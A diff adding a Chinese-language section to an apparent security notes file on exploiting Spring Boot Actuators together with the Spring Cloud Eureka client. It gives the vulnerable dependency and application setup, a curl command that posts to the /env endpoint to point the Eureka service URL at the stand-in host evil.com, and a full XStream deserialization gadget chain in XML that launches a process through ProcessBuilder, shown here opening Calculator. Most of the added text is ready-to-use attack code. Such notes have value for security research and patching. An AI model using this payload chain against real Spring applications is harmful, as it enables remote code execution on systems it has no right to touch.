@@ -88,6 +88,84 @@ public class EvilObject {
 
 }
 ```
+
+### Actuators + Spring Cloud
+
+Application上要有注解`@EnableEurekaClient`，才能反序列化命令执行。没有注解也能设置env的值。
+
+配置：
+```xml
+        <dependency>
+            <groupId>org.springframework.cloud</groupId>
+            <artifactId>spring-cloud-starter-netflix-eureka-client</artifactId>
+            <version>1.4.0.RELEASE</version>
+        </dependency>
+```
+
+代码：
+```
+import org.springframework.boot.SpringApplication;
+import org.springframework.boot.autoconfigure.SpringBootApplication;
+import org.springframework.cloud.netflix.eureka.EnableEurekaClient;
+
+@SpringBootApplication
+@EnableEurekaClient
+public class Application {
+    public static void main(String[] args) {
+        SpringApplication.run(Application.class, args);
+    }
+}
+```
+
+### EXP
+
+```
+curl -d 'eureka.client.serviceUrl.defaultZone=http://evil.com/n/xstream' http://localhost:8090/env
+```
+
+http://evil.com/n/xstream的Content-Type需要是`application/xml`格式，内容：
+
+```
+<linked-hash-set>
+    <jdk.nashorn.internal.objects.NativeString>
+        <value class="com.sun.xml.internal.bind.v2.runtime.unmarshaller.Base64Data">
+            <dataHandler>
+                <dataSource class="com.sun.xml.internal.ws.encoding.xml.XMLMessage$XmlDataSource">
+                    <is class="javax.crypto.CipherInputStream">
+                        <cipher class="javax.crypto.NullCipher">
+                            <serviceIterator class="javax.imageio.spi.FilterIterator">
+                                <iter class="javax.imageio.spi.FilterIterator">
+                                    <iter class="java.util.Collections$EmptyIterator"/>
+                                    <next class="java.lang.ProcessBuilder">
+                                        <command>
+                                            <string>
+/Applications/Calculator.app/Contents/MacOS/Calculator
+</string>
+                                        </command>
+                                        <redirectErrorStream>false</redirectErrorStream>
+                                    </next>
+                                </iter>
+                                <filter class="javax.imageio.ImageIO$ContainsFilter">
+                                    <method>
+                                        <class>java.lang.ProcessBuilder</class>
+                                        <name>start</name>
+                                        <parameter-types/>
+                                    </method>
+                                    <name>foo</name>
+                                </filter>
+                                <next class="string">foo</next>
+                            </serviceIterator>
+                            <lock/>
+                        </cipher>
+                        <input class="java.lang.ProcessBuilder$NullInputStream"/>
+                        <ibuffer/>
+                    </is>
+                </dataSource>
+            </dataHandler>
+        </value>
+    </jdk.nashorn.internal.objects.NativeString>
+</linked-hash-set>
+```
 ## Reference
 
 - [Exploiting Spring Boot Actuators
